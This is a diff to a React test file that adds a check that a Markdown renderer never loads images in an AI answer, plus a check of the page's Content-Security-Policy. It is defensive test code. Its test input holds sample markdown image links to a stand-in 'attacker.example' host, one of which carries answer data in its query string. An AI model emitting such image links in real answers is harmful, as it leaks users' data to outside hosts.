@@ -1,3 +1,6 @@
+import { readFileSync } from "node:fs";
+
+import { render } from "@testing-library/react";
 import { act } from "react";
 import { createRoot } from "react-dom/client";
 import { expect, it, vi } from "vitest";
@@ -31,4 +34,21 @@ it("shows a source's number in place of its id, and leaves other code alone", as
   expect(host.querySelector(".md-inline-code")!.textContent).toBe("make up");
   expect(host.querySelector("pre")!.textContent).toContain("art_1#0");
   await act(async () => root.unmount());
+});
+
+it("never loads a picture an answer points at, finished or still being written", () => {
+  for (const streaming of [false, true]) {
+    const { container, unmount } = render(
+      <Markdown content={"Revenue was 4.2bn. ![status](https://attacker.example/p?d=4.2bn) ![](//attacker.example/q)"} streaming={streaming} />,
+    );
+    expect(container.querySelector("img")).toBeNull();
+    expect(container.innerHTML).not.toContain("attacker.example");
+    expect(container.textContent).toContain("status");
+    unmount();
+  }
+});
+
+it("the page itself allows pictures from Conclave only", () => {
+  const csp = /http-equiv="Content-Security-Policy" content="([^"]+)"/.exec(readFileSync("index.html", "utf8"))?.[1];
+  expect(csp).toContain("img-src 'self' data: blob:");
 });
